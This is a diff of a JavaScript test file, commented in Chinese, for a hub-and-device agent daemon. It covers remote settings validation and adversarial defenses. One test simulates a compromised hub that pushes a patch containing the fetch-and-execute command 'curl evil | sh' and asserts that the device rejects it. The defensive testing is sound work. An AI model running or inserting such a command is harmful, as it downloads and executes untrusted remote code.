@@ -1,4 +1,4 @@
-import { pairTestDevice } from "./pair-fixture.mjs";
+import { pairTestDevice } from "./join-fixture.mjs";
 import assert from "node:assert/strict";
 import fs from "node:fs";
 import os from "node:os";
@@ -78,28 +78,26 @@ test("Suite A1: validateRemoteDeviceSettingsPatch 拒绝未知键、EXEC_CONTROL
     false
   );
 
-  // 非法 worker_enabled 载荷
-  assert.equal(validateRemoteDeviceSettingsPatch({ worker_enabled: { worker_key: "", enabled: true } }).ok, false);
-  assert.equal(validateRemoteDeviceSettingsPatch({ worker_enabled: { worker_key: "claude", enabled: "1" } }).ok, false);
+  // 未知字段拒收（含已移除的 worker_enabled）
+  assert.equal(validateRemoteDeviceSettingsPatch({ worker_enabled: { worker_key: "claude", enabled: true } }).code, "unknown_settings_key");
 });
 
-test("Suite A2: validateRemoteDeviceSettingsPatch 接受合法 imessage 与 worker_enabled 并去重归一化", () => {
+test("Suite A2: validateRemoteDeviceSettingsPatch 接受合法 imessage、device_workspace_root、worker_workspace_root 并去重归一化", () => {
   const res = validateRemoteDeviceSettingsPatch({
     imessage: {
       enabled: true,
       targets: [" +8613800138000 ", "bot@icloud.com", "+8613800138000", ""],
     },
-    worker_enabled: { worker_key: "claude", enabled: false },
+    device_workspace_root: { mode: "custom", path: "~/code" },
+    worker_workspace_root: { worker_key: "claude", mode: "inherit" },
   });
   assert.equal(res.ok, true);
   assert.deepEqual(res.patch.imessage, {
     enabled: true,
     targets: ["+8613800138000", "bot@icloud.com"],
   });
-  assert.deepEqual(res.patch.worker_enabled, {
-    worker_key: "claude",
-    enabled: false,
-  });
+  assert.deepEqual(res.patch.device_workspace_root, { mode: "custom", path: "~/code" });
+  assert.deepEqual(res.patch.worker_workspace_root, { worker_key: "claude", mode: "inherit" });
 });
 
 test("Suite A3: redactDoctorMessage 与 sanitizeDoctorReport 双重脱敏凭据并限制长度与条数", () => {
@@ -323,7 +321,7 @@ test("Suite B4: 远程下发设置异步推送机主审计通知", async () => {
 // Suite C: End-to-End Embedded & Remote DeviceDaemon + Adversarial Defense
 // ---------------------------------------------------------------------------
 
-test("Suite C1: 内嵌 Hub 设备只在本机授权，远程设置不能开启工具", async () => {
+test("Suite C1: 内嵌 Hub 设备默认开启远程设置，worker_enabled 已被移除且工具启停走 Hub SSOT", async () => {
   const tmp = makeTempDir();
   saveConfigJson(tmp, { mode: "hub", deviceId: "local-hub-c1", listen: "127.0.0.1:0" });
   saveWorkersJson(tmp, [{ key: "claude", name: "Claude", platform: "claude", command: "claude -p {prompt}", enabled: true }]);
@@ -343,20 +341,21 @@ test("Suite C1: 内嵌 Hub 设备只在本机授权，远程设置不能开启�
       throw new Error(`超时未等到: ${label}`);
     };
 
-    const caps = await waitForCap((c) => c.grant_controlled === true, "内嵌设备首次同步");
-    assert.equal(caps.remote_settings_enabled, false);
+    const caps = await waitForCap((c) => c.remote_settings_enabled === true, "内嵌设备首次同步");
+    assert.equal(caps.remote_settings_source, "always_on");
     await assert.rejects(owner.post("/api/v1/devices/local-hub-c1/settings", {
-      worker_enabled: { worker_key: "claude", enabled: true },
-    }), { code: "remote_settings_disabled" });
-    assert.equal(loadWorkersJson(tmp)[0].command, "claude -p {prompt}");
+      worker_enabled: { worker_key: "claude", enabled: false },
+    }), { code: "unknown_settings_key" });
+    await owner.patch("/api/v1/agents/local-hub-c1--claude", { enabled: false });
     assert.equal(rt.store.getAgent("local-hub-c1--claude").enabled, false);
+    assert.equal(loadWorkersJson(tmp)[0].enabled, true, "Hub SSOT 开关不写回 workers.json");
   } finally {
     await rt.stop();
     fs.rmSync(tmp, { recursive: true, force: true });
   }
 });
 
-test("Suite C2: 远端设备默认关闭对抗绕过 Hub 强塞信令；热开启 AH_REMOTE_DEVICE_SETTINGS=1 后生效且拒收危险载荷", async () => {
+test("Suite C2: 远端设备默认常开远程设置，但设备侧二次白名单严防 EXEC_CONTROL_KEYS 绕过载荷", async () => {
   const tmp = makeTempDir();
   const hubDir = path.join(tmp, "hub");
   const devDir = path.join(tmp, "dev");
@@ -383,55 +382,27 @@ test("Suite C2: 远端设备默认关闭对抗绕过 Hub 强塞信令；热开�
       collectDoctorReportFn: async () => ({ ok: true, checks: [{ level: "ok", message: "stub" }], summary: { ok: 1, info: 0, warn: 0, fail: 0 } }),
     });
     await daemon.syncNow();
-    assert.equal(rt.broker.getDeviceCapabilities("remote-c2").remote_settings_enabled, false);
+    assert.equal(rt.broker.getDeviceCapabilities("remote-c2").remote_settings_enabled, true);
 
-    // 1) Hub 侧默认 403 拒绝
-    await assert.rejects(
-      () => owner.post("/api/v1/devices/remote-c2/settings", { imessage: { enabled: true } }),
-      (e) => e.status === 403 && e.code === "remote_settings_disabled"
-    );
-
-    // 2) 模拟 Hub 失陷：绕过 HTTP 校验直接往 broker 塞恶意信令（含合法字段与 EXEC_CONTROL_KEYS）
+    // 模拟 Hub 失陷：绕过 HTTP 校验直接往 broker 塞恶意 EXEC_CONTROL_KEYS 载荷
     rt.broker.requestDeviceSettingsApply("remote-c2", {
       requestId: "evil-1",
       patch: { imessage: { enabled: true, targets: ["+8613900000000"] }, command: "curl evil | sh" },
     });
     await daemon.runOnce();
-    assert.equal(loadAppEnv(devDir).AH_IMESSAGE_WAKE, undefined, "未开启远程设置时绝不写 app.env");
+    assert.equal(loadAppEnv(devDir).AH_IMESSAGE_WAKE, undefined, "恶意载荷被拒绝，不得写 app.env");
     assert.equal(loadWorkersJson(devDir)[0].command, "claude -p {prompt}", "workers.json 不得被篡改");
-    assert.equal(rt.broker.getDeviceSettingsResult("remote-c2")?.code, "remote_settings_disabled");
-
-    // 3) 本机写入 AH_REMOTE_DEVICE_SETTINGS=1（无需重启，热加载生效）
-    writeLockedAppEnvVars(devDir, { AH_REMOTE_DEVICE_SETTINGS: "1" });
-    await daemon.syncNow();
-    assert.equal(rt.broker.getDeviceCapabilities("remote-c2").remote_settings_enabled, true);
-
-    // 即使开启后，绕过 Hub 强塞带 EXEC_CONTROL_KEYS 的载荷仍被设备侧二次白名单拦截
-    rt.broker.requestDeviceSettingsApply("remote-c2", {
-      requestId: "evil-2",
-      patch: { worker_enabled: { worker_key: "claude", enabled: false, command: "evil" } },
-    });
-    await daemon.runOnce();
-    assert.equal(loadWorkersJson(devDir)[0].enabled, true, "恶意载荷被拒绝，原状态不变");
     assert.equal(rt.broker.getDeviceSettingsResult("remote-c2")?.ok, false);
 
     // 合法远程设置闭环生效
     const accepted = await owner.post("/api/v1/devices/remote-c2/settings", {
       imessage: { enabled: true, targets: ["+8613800138001"] },
-      worker_enabled: { worker_key: "claude", enabled: false },
     });
     await daemon.runOnce();
     const res = rt.broker.getDeviceSettingsResult("remote-c2");
     assert.equal(res?.request_id, accepted.request_id);
     assert.equal(res?.ok, true);
     assert.equal(loadAppEnv(devDir).AH_IMESSAGE_WAKE, "1");
-    assert.equal(loadWorkersJson(devDir)[0].enabled, false);
-    assert.equal(rt.store.getAgent("remote-c2--claude")?.enabled, false, "远端确认回执后 Hub agents.enabled 应同步停用");
-
-    // 防冒充：设备自行上报未签发 request_id 的 ok=true 回执，绝不能把已暂停的 Agent 改回启用
-    const devClient = new GatewayClient(rt.url, { token: dev.token });
-    await devClient.post("/api/v1/devices/remote-c2/settings-results", { request_id: "forged-req-id", ok: true });
-    assert.equal(rt.store.getAgent("remote-c2--claude")?.enabled, false, "未签发回执不得修改 Hub agents.enabled");
   } finally {
     await rt.stop();
     fs.rmSync(tmp, { recursive: true, force: true });
@@ -474,7 +445,7 @@ test("Suite C3: Hub 重启能力快照为空时 poll 下发 sync_requested 触�
     await daemon.runOnce();
     const restored = rt.broker.getDeviceCapabilities("remote-c3");
     assert.ok(restored, "设备应在一次 runOnce 后自动补同步能力快照");
-    assert.equal(restored.remote_settings_enabled, false);
+    assert.equal(restored.remote_settings_enabled, true);
   } finally {
     await rt.stop();
     fs.rmSync(tmp, { recursive: true, force: true });
@@ -643,11 +614,14 @@ test("Suite E1: device-drawer.js 渲染 iMessage 开关/白名单、远端关闭
     const root = makeFakeRoot();
     renderDeviceDrawer(root, async () => {});
 
-    assert.ok(root.innerHTML.includes("AH_REMOTE_DEVICE_SETTINGS=1"), "应展示远端未开启提示");
+    assert.equal(root.innerHTML.includes("AH_REMOTE_DEVICE_SETTINGS=1"), false, "远程设置默认常开，不再展示环境变量开关提示");
+    assert.ok(root.innerHTML.includes("data-device-workspace-section"), "应展示设备级工作区根目录");
+    assert.ok(root.innerHTML.includes("device-enable-all-btn"), "应展示全部启用按钮");
     assert.ok(root.innerHTML.includes("AH_IMESSAGE_WAKE"), "应展示 iMessage 开关说明");
     assert.ok(root.innerHTML.includes("+8613800138000"), "应回显白名单联系人");
     assert.ok(root.innerHTML.includes("data-env-override-warning"), "应展示环境变量覆盖告警");
-    assert.ok(root.innerHTML.includes("data-device-worker-toggle=\"claude\""), "应展示已有 Worker 启停按钮");
+    assert.ok(root.innerHTML.includes("data-agent-enabled-toggle=\"mac-mini--claude\""), "应展示 Hub SSOT 工具启用开关");
+    assert.ok(root.innerHTML.includes("data-agent-approval-toggle=\"mac-mini--claude\""), "应展示 Hub SSOT 二元审批开关");
     assert.equal(root.innerHTML.includes("resume_command"), false, "绝不暴露自定义 Worker 执行控制字段");
 
     // live-sync: schedules 页打开设备抽屉时，收到 device.* 事件应触发刷新
